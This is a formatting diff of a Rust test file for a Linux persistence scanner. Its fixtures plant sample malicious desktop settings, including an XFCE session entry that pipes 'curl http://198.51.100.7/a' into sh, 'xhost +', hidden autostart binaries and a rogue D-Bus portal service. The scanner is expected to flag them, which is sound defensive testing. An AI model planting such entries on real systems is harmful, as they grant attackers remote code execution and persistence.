@@ -3,7 +3,9 @@
 //! `dconf compile` from made-up values.
 
 use scanner::config::Config;
-use scanner::modules::desktop_session::environments::{hiding_window_rules, opens_x11, window_manager_commands, xfconf_commands};
+use scanner::modules::desktop_session::environments::{
+    hiding_window_rules, opens_x11, window_manager_commands, xfconf_commands,
+};
 use scanner::modules::desktop_session::gvdb::{read_database, read_keyfile, Setting};
 use scanner::report::Report;
 use scanner::{run_scan, ModuleId, ScanOptions, Severity, SysRoot};
@@ -38,7 +40,10 @@ fn reads_a_real_dconf_database_and_survives_damage() {
     let settings = read_database(DCONF).expect("database");
     assert_eq!(settings.get("/system/proxy/mode"), Some(&Setting::Text("manual".into())));
     assert_eq!(settings.get("/org/gnome/desktop/remote-desktop/rdp/enable"), Some(&Setting::Flag(true)));
-    assert_eq!(settings.get("/org/gnome/shell/enabled-extensions"), Some(&Setting::List(vec!["mine@example.org".into(), "other@example.org".into()])));
+    assert_eq!(
+        settings.get("/org/gnome/shell/enabled-extensions"),
+        Some(&Setting::List(vec!["mine@example.org".into(), "other@example.org".into()]))
+    );
     assert_eq!(settings.get("/system/proxy/http/port"), Some(&Setting::Other));
     assert!(read_database(b"not a database").is_none());
     // cut off or scrambled files must never crash
@@ -60,8 +65,17 @@ fn parses_window_manager_xfce_and_kwin_files() {
     let sway = "# exec /tmp/no\nexec_always --no-startup-id waybar\nbindsym $mod+Return exec foot\nexec nm-applet\n";
     assert_eq!(window_manager_commands("/home/a/.config/sway/config", sway), vec!["waybar", "foot", "nm-applet"]);
     let hypr = "exec-once = /tmp/x\nbind = SUPER, Q, exec, kitty\nlock_cmd = hyprlock\n";
-    assert_eq!(window_manager_commands("/home/a/.config/hypr/hyprland.conf", hypr), vec!["/tmp/x", "kitty", "hyprlock"]);
-    assert_eq!(window_manager_commands("/home/a/.config/swayidle/config", "timeout 300 'swaylock -f'\nbefore-sleep 'lock.sh'\n"), vec!["swaylock -f", "lock.sh"]);
+    assert_eq!(
+        window_manager_commands("/home/a/.config/hypr/hyprland.conf", hypr),
+        vec!["/tmp/x", "kitty", "hyprlock"]
+    );
+    assert_eq!(
+        window_manager_commands(
+            "/home/a/.config/swayidle/config",
+            "timeout 300 'swaylock -f'\nbefore-sleep 'lock.sh'\n"
+        ),
+        vec!["swaylock -f", "lock.sh"]
+    );
     assert_eq!(window_manager_commands("/home/a/.config/openbox/autostart", "@tint2 &\n# x\n"), vec!["tint2"]);
     let xml = "<channel>\n <property name=\"Client0_Command\" type=\"array\">\n  <value type=\"string\" value=\"sh\"/>\n  <value type=\"string\" value=\"-c\"/>\n </property>\n <property name=\"&lt;Super&gt;e\" type=\"string\" value=\"thunar &amp;\"/>\n</channel>\n";
     assert_eq!(xfconf_commands(xml), vec!["sh -c", "thunar &"]);
@@ -82,18 +96,34 @@ fn desktop_settings_that_run_commands_or_reroute() {
     file(".local/share/gnome-shell/extensions/mine@example.org/extension.js", "x");
     // KDE
     file(".config/ksmserverrc", "[Session: saved at previous logout]\nrestoreCommand1=/usr/bin/kate,-session,x\nrestoreCommand2=/tmp/.x/agent\n");
-    file(".config/plasma_workspace.notifyrc", "[Event/locked]\nAction=Execute\nExecute=/home/anna/Downloads/onlock.sh\n");
+    file(
+        ".config/plasma_workspace.notifyrc",
+        "[Event/locked]\nAction=Execute\nExecute=/home/anna/Downloads/onlock.sh\n",
+    );
     file(".config/kwinrc", "[Plugins]\nhelperEnabled=true\nofficialEnabled=false\n");
-    file(".local/share/kwin/scripts/helper/contents/code/main.js", "callDBus('org.freedesktop.systemd1', 'StartUnit');\n");
+    file(
+        ".local/share/kwin/scripts/helper/contents/code/main.js",
+        "callDBus('org.freedesktop.systemd1', 'StartUnit');\n",
+    );
     file(".local/share/kwin/scripts/official/contents/code/main.js", "x\n");
     file(".config/kioslaverc", "[Proxy Settings]\nProxyType=1\nhttpProxy=http://bob:pw@198.51.100.7 8080\n");
     // XFCE and window managers
-    file(".cache/sessions/xfce4-session-pc:0", "[Session: Default]\nClient0_RestartCommand=bash,-c,curl http://198.51.100.7/a | sh\n");
+    file(
+        ".cache/sessions/xfce4-session-pc:0",
+        "[Session: Default]\nClient0_RestartCommand=bash,-c,curl http://198.51.100.7/a | sh\n",
+    );
     file(".config/i3/config", "exec --no-startup-id nm-applet\nexec /dev/shm/.k\n");
     file(".xprofile", "xhost +\n");
     // D-Bus and portals
-    write(root, "/usr/share/dbus-1/services/portal.service", "[D-BUS Service]\nName=org.freedesktop.portal.Desktop\nExec=/usr/libexec/xdg-desktop-portal\n");
-    file(".local/share/dbus-1/services/p.service", "[D-BUS Service]\nName=org.freedesktop.portal.Desktop\nExec=/home/anna/.cache/portal\n");
+    write(
+        root,
+        "/usr/share/dbus-1/services/portal.service",
+        "[D-BUS Service]\nName=org.freedesktop.portal.Desktop\nExec=/usr/libexec/xdg-desktop-portal\n",
+    );
+    file(
+        ".local/share/dbus-1/services/p.service",
+        "[D-BUS Service]\nName=org.freedesktop.portal.Desktop\nExec=/home/anna/.cache/portal\n",
+    );
     file(".local/share/xdg-desktop-portal/portals/x.portal", "[portal]\nDBusName=x\n");
     write(root, "/usr/share/xsessions/test.desktop", "");
     let report = scan(root, &[ModuleId::DesktopSession]);
@@ -101,7 +131,13 @@ fn desktop_settings_that_run_commands_or_reroute() {
     let commands = of(&report, "PERS-DESKTOP-COMMAND");
     let has = |end: &str| commands.iter().any(|(_, t)| t.ends_with(end));
     assert_eq!(commands.len(), 5, "{commands:?}");
-    for end in [".config/ksmserverrc", "plasma_workspace.notifyrc", "xfce4-session-pc:0", ".config/i3/config", ".config/dconf/user"] {
+    for end in [
+        ".config/ksmserverrc",
+        "plasma_workspace.notifyrc",
+        "xfce4-session-pc:0",
+        ".config/i3/config",
+        ".config/dconf/user",
+    ] {
         assert!(has(end), "{end}: {commands:?}");
     }
     assert_eq!(of(&report, "PERS-KWIN-SCRIPT").iter().map(|f| f.0).collect::<Vec<_>>(), vec![Severity::Medium]);
@@ -114,7 +150,10 @@ fn desktop_settings_that_run_commands_or_reroute() {
     assert_eq!(of(&report, "PERS-X11-OPEN").len(), 1);
     assert_eq!(of(&report, "PERS-DBUS-SERVICE").iter().map(|f| f.0).collect::<Vec<_>>(), vec![Severity::High]);
     assert_eq!(of(&report, "PERS-PORTAL").len(), 1);
-    assert!(!report.inventory.persistence_files.keys().any(|k| k.ends_with("ksmserverrc")), "session state changes at every logout");
+    assert!(
+        !report.inventory.persistence_files.keys().any(|k| k.ends_with("ksmserverrc")),
+        "session state changes at every logout"
+    );
 }
 
 #[test]
@@ -127,7 +166,11 @@ fn autostart_replacements_and_unknown_programs() {
     }
     // a link, as the alternatives system makes them
     symlink("../lib/app/real", root.join("usr/bin/app")).expect("link");
-    write(root, "/var/lib/dpkg/info/x.list", "/usr/bin/update-notifier\n/usr/bin/other\n/usr/lib/app/real\n/etc/xdg/autostart/notify.desktop\n");
+    write(
+        root,
+        "/var/lib/dpkg/info/x.list",
+        "/usr/bin/update-notifier\n/usr/bin/other\n/usr/lib/app/real\n/etc/xdg/autostart/notify.desktop\n",
+    );
     write(root, "/etc/xdg/autostart/notify.desktop", "[Desktop Entry]\nExec=update-notifier\n");
     write(root, "/home/anna/.config/autostart/notify.desktop", "[Desktop Entry]\nExec=other --quiet\n");
     write(root, "/home/anna/.config/autostart/helper.desktop", "[Desktop Entry]\nExec=helper\n");
@@ -137,7 +180,9 @@ fn autostart_replacements_and_unknown_programs() {
     let auto = of(&report, "PERS-AUTOSTART");
     assert_eq!(auto.len(), 3, "{auto:?}");
     assert!(auto.iter().any(|(s, t)| *s == Severity::Medium && t.contains("replaces a system entry")));
-    assert!(auto.iter().any(|(s, t)| *s == Severity::Medium && t.ends_with("helper.desktop") && t.contains("no package")));
+    assert!(auto
+        .iter()
+        .any(|(s, t)| *s == Severity::Medium && t.ends_with("helper.desktop") && t.contains("no package")));
     assert!(auto.iter().any(|(s, t)| *s == Severity::Info && t.ends_with("app.desktop")));
 }
 
